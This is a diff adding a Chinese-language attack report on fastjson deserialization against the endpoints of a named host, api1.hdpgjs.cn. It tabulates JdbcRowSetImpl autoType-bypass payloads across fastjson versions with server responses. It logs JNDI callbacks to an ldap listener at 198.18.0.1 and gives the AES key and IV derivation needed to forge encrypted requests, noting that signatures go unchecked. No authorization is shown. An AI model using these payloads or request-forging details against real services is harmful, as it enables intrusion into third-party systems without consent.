@@ -1,0 +1,27 @@
+## 结论
+api1.hdpgjs.cn 的 /dy-svr/* 统一把 AES-CBC 解密后的请求体交给 fastjson 解析（顶层 @type 生效），但 autoType 为默认关闭，只有内置 deserializer 映射中的类被放行；九类主流绕过全部被拒。SnakeYAML / XML 反序列化无入口。
+
+## 探针矩阵（POST /dy-svr/users/usernameLogin，基线 20101「账号不存在」）
+| 载荷 | code | 说明 |
+|---|---|---|
+| {"@type":"com.alibaba.fastjson.JSONObject"} | 20101 | 放行（internalWhite/deserializer 映射） |
+| {"@type":"java.lang.Object"} | 20101 | 放行 |
+| {"@type":"java.util.HashMap"} | 20001 | **拒绝 → autoType 关闭的判据**（autoType 开启时 HashMap 必然成功） |
+| {"@type":"java.lang.Class","val":"com.sun.rowset.JdbcRowSetImpl"} | 20001 | 1.2.47 Class 缓存绕过失效 |
+| {"@type":"LLcom.sun.rowset.JdbcRowSetImpl;;"} | 20001 | 1.2.42 双写失效 |
+| {"@type":"[com.sun.rowset.JdbcRowSetImpl"} | 20001 | 1.2.41 数组绕过失效 |
+| {"@type":"java.lang.Object","@type":"com.sun.rowset.JdbcRowSetImpl"} | 20001 | 1.2.68 双 @type 失效（顶层无 expectClass） |
+| {"username":{"@type":"java.util.HashMap"},...} | 20101 | 字段级对象不报错 → 无 JSON.parseObject(body, Xxx.class) 二次解析 |
+| $ref / 嵌套 JSONObject / 空白·制表符·大小写变形 | 20001 | 全灭 |
+
+## 回连实测
+本机 198.18.0.1:13890 起 TCP 监听，发 5 种 JdbcRowSetImpl（ldap://198.18.0.1:13890/Exploit）→ 全部 20001、30 秒 0 连接。注意：这是 autoType 拒绝阶段的零回连，**不能**据此判定目标出网能力。
+
+## 格式判定
+同字段集分别用 JSON / YAML block / XML 序列化并加密：JSON→20101，YAML→20001，XML→20001。→ 主解析器只吃严格 JSON，SnakeYAML/XXE 无入口。
+
+## 证伪条件
+若某 handler 内部单独 Yaml.load/XmlMapper，或存在 JSON.parseObject(body, Xxx.class) 的 expectClass 上下文（1.2.68 可再试），结论需修正。已抽样 9+ 入口（users/content2/ai/pay/wallet/jumpUrls）行为一致。
+
+## 复刻
+协议脚本：D:/Atrex/ARTEX/ARTEX/app/data/tasks/34/i59901/c.py（AES key=SIGNKEY[:4]+bundle[:6]+t[-6:]，IV=device[:6]+SIGNKEY[-4:]+bundle[-6:]，ZeroPadding，服务端不校验 sign）。
